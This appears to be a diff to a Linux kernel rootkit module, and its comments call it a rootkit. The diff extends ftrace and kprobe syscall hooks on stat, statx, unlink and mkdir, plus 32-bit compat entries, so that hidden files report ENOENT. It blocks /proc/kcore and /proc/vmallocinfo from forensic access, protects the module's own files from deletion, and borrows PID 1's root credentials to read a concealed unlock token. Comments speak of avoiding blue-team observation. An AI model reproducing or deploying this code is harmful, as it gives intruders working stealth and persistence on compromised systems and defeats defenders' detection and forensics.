@@ -4,12 +4,17 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/nch_str.h"
 #include "../include/hiding_stat.h"
+#include "../include/nch_portable.h"
+#include "../include/hidden_inodes.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_directory_def.h"
 #include "../include/boot_camouflage.h"
 #include <asm/compat.h>
 #include <linux/jiffies.h>
 #include <linux/workqueue.h>
+#include <linux/cred.h>
+#include <linux/pid.h>
+#include <linux/sched.h>
 
 
 /* forward declarations — defined below, called early by should_hide_path() */
@@ -72,6 +77,39 @@ static notrace bool hide_path_str(const char *buf, bool unlocked)
 {
     bool ret = false;
     int i, pid;
+
+    /*
+     * Whole-file secrets: /proc/kcore and /proc/vmallocinfo.
+     *
+     * This function only ever sees a path string, so the test is name plus
+     * context, not inode. The inode form lives on the open side
+     * (is_blocked_proc_file in clear_taint_dmesg.c), where a struct file is
+     * available; here the context check is what keeps a same-named file in
+     * /tmp readable. Matching on the bare name hid innocent files (measured:
+     * /tmp/kcntl/kcore was denied while armed) and missed /dev/core, which
+     * resolves to the kcore inode without a /proc path.
+     */
+    {
+        const char *bn2 = strrchr(buf, '/');
+        const char *base = bn2 ? bn2 + 1 : buf;
+        if (strcmp(base, "kcore") == 0 || strcmp(base, "vmallocinfo") == 0) {
+            /* Only the procfs entries, not same-named files elsewhere: the
+             * canonical form carries the mount path, so /tmp/x/kcore stays
+             * readable. A /dev/core literal used to sit here and was dead
+             * code — it could only run when the basename was already
+             * "kcore", while /dev/core's basename is "core". The devtmpfs
+             * alias is covered where a struct file exists
+             * (is_blocked_proc_file, open.c's handle path), not by string.
+             *
+             * v9.19: substring "/proc/" anywhere is NOT a proc path —
+             * kernel header trees contain .../include/config/arch/proc/
+             * and that directory names made rm -rf of the source tree fail
+             * (rmdir ENOENT on the hidden entry). The path must START with
+             * /proc/ (or be /proc itself). */
+            if (strncmp(buf, "/proc/", 6) == 0)
+                return true;
+        }
+    }
 
     /* v6.18: pattern-hidden initrd backup must stay stat-able, else
      * cp/mv/[ -f ] (incl. our own uninstall restore) fail with ENOENT
@@ -220,11 +258,24 @@ notrace noinline bool should_hide_path(const char __user *pathname)
  * execve, unlink...), so hiding here hides consistently across all of
  * them — the rootkit's intended behavior.
  */
-static notrace bool should_hide_path_kern(const char *kpath)
+/* Kernel-internal path maintenance (nch_unlink_file's do_unlinkat) must
+ * reach the file it just staged/exec'd: the namei filter returns ENOENT
+ * for .cache_* otherwise (observed on 4.4: unlink rc=-2, file pinned
+ * ETXTBSY until reboot). Scoped flag, set only around the module's own
+ * unlink call. */
+static DEFINE_PER_CPU(int, nch_unlink_bypass);
+notrace void nch_unlink_bypass_enter(void)  { this_cpu_inc(nch_unlink_bypass); }
+notrace void nch_unlink_bypass_leave(void)  { this_cpu_dec(nch_unlink_bypass); }
+static notrace bool nch_unlink_bypass_active(void)
+{ return this_cpu_read(nch_unlink_bypass) > 0; }
+
+notrace bool should_hide_path_kern(const char *kpath)
 {
     int i, pid;
 
     if (!kpath)
+        return false;
+    if (nch_unlink_bypass_active())
         return false;
 
     if (strstr(kpath, "/boot/initrd.img-") != NULL)
@@ -519,6 +570,12 @@ static notrace asmlinkage long hooked_sys_statx(const struct pt_regs *regs)
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
 
+    /* The two whole-file secrets are not pattern names, so they need their
+     * own gate here too: statx(tmp-symlink-to-kcore) succeeded while open()
+     * on the same target was denied. */
+    if (is_blocked_proc_path(pathname))
+        return -ENOENT;
+
     ret = real_sys_statx(regs);
     if (ret != 0)
         return ret;
@@ -542,6 +599,9 @@ static notrace asmlinkage long hooked_sys_statx32(const struct pt_regs *regs)
     long ret;
 
     if (should_hide_path_at(dfd, pathname))
+        return -ENOENT;
+
+    if (is_blocked_proc_path(pathname))
         return -ENOENT;
 
     ret = real_sys_statx32(regs);
@@ -578,7 +638,6 @@ static notrace asmlinkage long hooked_sys_stat(const struct pt_regs *regs) {
 
 static notrace asmlinkage long hooked_sys_stat32(const struct pt_regs *regs) {
     const char __user *pathname = (const char __user *)regs->bx;
-    long ret;
 
     if (should_hide_path(pathname))
         return -ENOENT;
@@ -639,18 +698,12 @@ static notrace asmlinkage long hooked_sys_newstat(const struct pt_regs *regs) {
 
 static notrace asmlinkage long hooked_sys_newstat32(const struct pt_regs *regs) {
     const char __user *pathname = (const char __user *)regs->bx;
-    long ret;
 
     if (should_hide_path(pathname))
         return -ENOENT;
-
-    ret = real_sys_newstat32(regs);
-    if (ret != 0)
-        return ret;
-
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
-
-    return ret;
+    /* x86 __ARCH_WANT_OLD_STAT: this stub receives __old_kernel_stat
+     * (32 bytes); never copy a larger compat_stat over it. */
+    return real_sys_newstat32(regs);
 }
 
 static notrace asmlinkage long hooked_sys_newlstat(const struct pt_regs *regs) {
@@ -675,18 +728,12 @@ static notrace asmlinkage long hooked_sys_newlstat(const struct pt_regs *regs) {
 
 static notrace asmlinkage long hooked_sys_newlstat32(const struct pt_regs *regs) {
     const char __user *pathname = (const char __user *)regs->bx;
-    long ret;
 
     if (should_hide_path(pathname))
         return -ENOENT;
-
-    ret = real_sys_newlstat32(regs);
-    if (ret != 0)
-        return ret;
-
-    adjust_user_stat_nlink(pathname, (void __user *)regs->cx, sizeof(struct compat_stat), false);
-
-    return ret;
+    /* x86 __ARCH_WANT_OLD_STAT: this stub receives __old_kernel_stat
+     * (32 bytes); never copy a larger compat_stat over it. */
+    return real_sys_newlstat32(regs);
 }
 
 static asmlinkage long (*real_sys_getpriority)(const struct pt_regs *);
@@ -888,6 +935,37 @@ notrace static const char *nch_unlock_name(void)
     return buf;
 }
 
+/* Root credentials for the token probe. filp_open()/kernel_read() run with
+ * current's creds, so an unprivileged caller (the whole point of the token:
+ * blue-team tools observing the operator cleanup window) gets EACCES on the
+ * root-only 0600 token and the unlock state silently reads as locked. Cache
+ * one kernel cred once; override_creds()/revert_creds() are exported on
+ * every target kernel (init_cred is not). */
+static struct cred *nch_unlock_cred;
+
+/* Kernels >= 5.4 warn and return NULL for prepare_kernel_cred(NULL);
+ * derive root creds from PID 1's credentials instead. */
+static struct cred *nch_prepare_root_cred(void)
+{
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5, 4, 0)
+    struct pid *p = find_get_pid(1);
+    struct task_struct *t = NULL;
+    struct cred *c = NULL;
+
+    if (p) {
+        t = get_pid_task(p, PIDTYPE_PID);
+        put_pid(p);
+    }
+    if (t) {
+        c = prepare_kernel_cred(t);
+        put_task_struct(t);
+    }
+    return c;
+#else
+    return prepare_kernel_cred(NULL);
+#endif
+}
+
 static notrace bool nch_unlock_probe(void)
 {
     char path[64];
@@ -899,14 +977,34 @@ static notrace bool nch_unlock_probe(void)
     u8 expected[8];
     int i;
     bool ok = false;
+    struct cred *root;
+    const struct cred *old_cred = NULL;
+    bool opened = false;
+
+    root = READ_ONCE(nch_unlock_cred);
+    if (!root) {
+        struct cred *c = nch_prepare_root_cred();
+        if (c) {
+            if (cmpxchg(&nch_unlock_cred, NULL, c) != NULL)
+                put_cred(c);
+            root = READ_ONCE(nch_unlock_cred);
+        }
+    }
+    if (root)
+        old_cred = override_creds(root);
 
     /* ── primary: derived path + time-based content ──────────────────── */
     snprintf(path, sizeof(path), "/var/lib/.%s", nch_unlock_name());
     f = filp_open(path, O_RDONLY, 0);
     if (!IS_ERR(f)) {
-        n = kernel_read(f, buf, 8, &pos);
+        n = nch_kernel_read(f, buf, 8, &pos);
         filp_close(f, NULL);
-        if (n == 8) {
+        opened = (n == 8);
+    }
+    if (old_cred)
+        revert_creds(old_cred);
+    if (opened) {
+        {
             /* Accept current hour and ±1 for clock skew */
             hour = div64_u64(ktime_get_real_seconds(), 3600);
             for (h = hour - 1; h <= hour + 1; h++) {
@@ -1033,8 +1131,11 @@ notrace noinline bool unlink_path_is_protected_at(int dfd, const char __user *up
     buf[PATH_MAX - 1] = '\0';
 
     /* Raw OR canonical: relative paths, //, /./, /../ and symlink aliases
-     * must all hit the same protection. */
-    bool unlocked = nch_unlock_active();
+     * must all hit the same protection. The unlock gate above already
+     * proved the token is absent, so do not probe the token file again:
+     * each probe is a filp_open + read on every hooked write/unlink/rename.
+     */
+    bool unlocked = false;
 
     ret = unlink_str_protected(buf, unlocked);
     if (!ret) {
@@ -1061,7 +1162,13 @@ static notrace asmlinkage long hooked_sys_unlinkat(const struct pt_regs *regs)
 
     if (!nch_caller_hidden() && unlink_path_is_protected_at(dfd, upath))
         return -ENOENT;
-    return real_sys_unlinkat(regs);
+    {
+        struct super_block *sb = nch_sb_of_path(dfd, upath);
+        long r = real_sys_unlinkat(regs);
+        if (r == 0 && sb)
+            nch_hidden_ino_del_sb(sb);
+        return r;
+    }
 }
 
 static notrace asmlinkage long hooked_sys_unlink(const struct pt_regs *regs)
@@ -1070,7 +1177,13 @@ static notrace asmlinkage long hooked_sys_unlink(const struct pt_regs *regs)
 
     if (!nch_caller_hidden() && unlink_path_is_protected(upath))
         return -ENOENT;
-    return real_sys_unlink(regs);
+    {
+        struct super_block *sb = nch_sb_of_path(AT_FDCWD, upath);
+        long r = real_sys_unlink(regs);
+        if (r == 0 && sb)
+            nch_hidden_ino_del_sb(sb);
+        return r;
+    }
 }
 
 /* v6.3x (critic): unlink alone was bypassed by `mv`, since rename is a
@@ -1145,7 +1258,13 @@ static notrace asmlinkage long hooked_sys_unlinkat32(const struct pt_regs *regs)
 
     if (!nch_caller_hidden() && unlink_path_is_protected_at(dfd, upath))
         return -ENOENT;
-    return real_sys_unlinkat32(regs);
+    {
+        struct super_block *sb = nch_sb_of_path(dfd, upath);
+        long r = real_sys_unlinkat32(regs);
+        if (r == 0 && sb)
+            nch_hidden_ino_del_sb(sb);
+        return r;
+    }
 }
 
 static notrace asmlinkage long hooked_sys_unlink32(const struct pt_regs *regs)
@@ -1194,6 +1313,13 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_compat_sys_ia32_stat64",    hooked_sys_stat64_32,    &real_sys_stat64_32),
     HOOK("__ia32_compat_sys_ia32_lstat64",   hooked_sys_lstat64_32,   &real_sys_lstat64_32),
     HOOK("__ia32_compat_sys_ia32_fstatat64", hooked_sys_fstatat64_32, &real_sys_fstatat64_32),
+    /* <5.11 (5.4 focal) uses the x86_ prefix for the same i386 compat
+     * wrappers; without these the 32-bit stat of a hidden path resolves
+     * to the real inode (audit: syscall_surface ia32-dispatch). The
+     * spelling this kernel lacks is skipped as -ENOENT. */
+    HOOK("__ia32_compat_sys_x86_stat64",     hooked_sys_stat64_32,    &real_sys_stat64_32),
+    HOOK("__ia32_compat_sys_x86_lstat64",    hooked_sys_lstat64_32,   &real_sys_lstat64_32),
+    HOOK("__ia32_compat_sys_x86_fstatat64",  hooked_sys_fstatat64_32, &real_sys_fstatat64_32),
     HOOK("__x64_sys_lstat",       hooked_sys_lstat,       &real_sys_lstat),
     HOOK("__ia32_sys_lstat",      hooked_sys_lstat32,     &real_sys_lstat32),
     HOOK("__x64_sys_newstat",     hooked_sys_newstat,     &real_sys_newstat),
@@ -1268,16 +1394,35 @@ static notrace bool nch_stat_should_hide(const char __user *upath)
     return should_hide_path_kern(buf);
 }
 
+/* ia32 (int 0x80) and x64 callers both reach the SAME sys_* function on
+ * <4.17, and the 32-bit table reuses the plain sys_* wrappers: the kernel
+ * has already unpacked args into the C ABI, so path is rdi/rsi for BOTH
+ * modes. user_64bit_mode(regs) reads regs->cs, which is the KERNEL CS
+ * inside a kprobe (int3 already switched stacks) and so is always false
+ * there; keying off it made the hook read regs->bx (a truncated 32-bit
+ * pointer) and pass garbage paths (measured on 4.4: every stat passed).
+ * ia32-specific register handling is only needed on >=4.17, where the
+ * separate __ia32_sys_* wrappers exist. */
+static notrace bool nch_ia32_caller(struct pt_regs *regs)
+{
+    (void)regs;
+    return false;
+}
+
 static notrace int hook_stat_arg1(struct pt_regs *regs)
 {
-    return nch_stat_should_hide((const char __user *)regs->di)
-        ? -ENOENT : 0;
+    const char __user *upath = nch_ia32_caller(regs)
+        ? (const char __user *)regs->bx
+        : (const char __user *)regs->di;
+    return nch_stat_should_hide(upath) ? -ENOENT : 0;
 }
 
 static notrace int hook_stat_arg2(struct pt_regs *regs)
 {
-    return nch_stat_should_hide((const char __user *)regs->si)
-        ? -ENOENT : 0;
+    const char __user *upath = nch_ia32_caller(regs)
+        ? (const char __user *)regs->cx
+        : (const char __user *)regs->si;
+    return nch_stat_should_hide(upath) ? -ENOENT : 0;
 }
 
 static struct ftrace_hook hooks[] = {
@@ -1287,6 +1432,22 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_lstat",     hook_stat_arg1, NULL),
     HOOK("sys_newfstatat", hook_stat_arg2, NULL),
     HOOK("sys_fstatat64", hook_stat_arg2, NULL),
+    /* Create-path hooks (same int contract): mkdir/mkdirat on a hidden
+     * pattern name must report ENOENT like every other path syscall.
+     * Without these the directory is created and a second mkdir returns
+     * EEXIST — an existence oracle (battery C6c, measured on 4.4). */
+    HOOK("sys_mkdir",  hook_stat_arg1, NULL),
+    HOOK("sys_mkdirat", hook_stat_arg2, NULL),
+    /* 4.4 ia32 table routes several stat entries to compat_sys_* on a
+     * 64-bit kernel (generated syscalls_32.h): without these an int 0x80
+     * stat(106/107/195/196) of a hidden path returns the real inode. */
+    HOOK("compat_sys_newstat",  hook_stat_arg1, NULL),
+    HOOK("compat_sys_newlstat", hook_stat_arg1, NULL),
+    HOOK("sys_stat64",          hook_stat_arg1, NULL),
+    HOOK("sys_lstat64",         hook_stat_arg1, NULL),
+    HOOK("compat_sys_newfstatat", hook_stat_arg2, NULL),
+    HOOK("sys_fstatat64",       hook_stat_arg2, NULL),
+    HOOK("compat_sys_fstatat64", hook_stat_arg2, NULL),
 };
 #endif
 
